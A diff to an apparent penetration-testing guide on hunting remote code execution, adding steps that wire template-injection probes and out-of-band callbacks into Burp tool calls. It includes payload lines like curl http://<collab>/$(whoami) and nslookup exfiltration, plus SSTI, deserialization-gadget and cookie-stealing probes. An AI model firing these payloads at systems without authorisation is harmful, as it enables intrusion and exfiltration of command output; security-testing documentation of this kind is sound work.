@@ -246,6 +246,8 @@ window.open(features)             // Electron window.open feature-string injecti
 
 3. **Check template injection in every config field.** In any management UI that accepts free-form configuration (log destinations, notification formats, proxy settings), submit `{{7*7}}`, `${7*7}`, `<%= 7*7 %>`. Look for `49` in responses, logs, or DNS callbacks. Follow with engine-specific escalation (Jinja2 → `os.popen`, Velocity → Runtime, Smarty → `{php}`, Liquid → `to_yaml`).
 
+   **Burp wiring:** Send each SSTI probe via `burp_send_http1_request(content, targetHostname, targetPort, usesHttps)` and inspect the response for computed expressions (`49`). Save confirmed SSTI→RCE with `burp_create_repeater_tab(content, targetHostname, targetPort, usesHttps, tabName="rce-ssti")`.
+
 4. **Test YAML/XML/serialized input for code execution.** Any endpoint accepting `Content-Type: application/yaml`, `application/xml`, or `application/x-java-serialized-object`:
    - SnakeYAML: submit `!!javax.script.ScriptEngineManager` gadget
    - Ruby YAML: submit `!ruby/object:Gem::Installer` gadget
@@ -261,6 +263,8 @@ window.open(features)             // Electron window.open feature-string injecti
 8. **Test OAuth redirect URI and URL scheme handlers.** Mobile apps processing `javascript:` or `intent://` URIs via OAuth redirect may execute JavaScript. Try `javascript:alert(document.cookie)` and custom scheme URIs.
 
 9. **Verify with out-of-band callbacks.** Never rely solely on visible output. Use Burp Collaborator, `openswarm-oob`, interactsh, or `canarytokens.org` DNS tokens. Blind RCE is common in backend processors. When OOB is blocked, use **timing probes** — WebLogic XMLDecoder `Thread.sleep` / SQL heavy queries prove exec with a 12-second response.
+
+   **Burp wiring:** Call `burp_generate_collaborator_payload()` → embed the Collaborator domain in your RCE payload (e.g., `curl http://<collab>/$(whoami)` or `nslookup $(whoami).<collab>`) → send via `burp_send_http1_request()` → poll `burp_get_collaborator_interactions(payloadId)` at 15s, 60s, 5min for DNS/HTTP callbacks containing command output.
 
 10. **Chain privileges.** A low-severity misconfiguration (editor role, CSRF, path traversal) combined with an RCE primitive equals critical. Always ask: "what can I reach from here?"
 
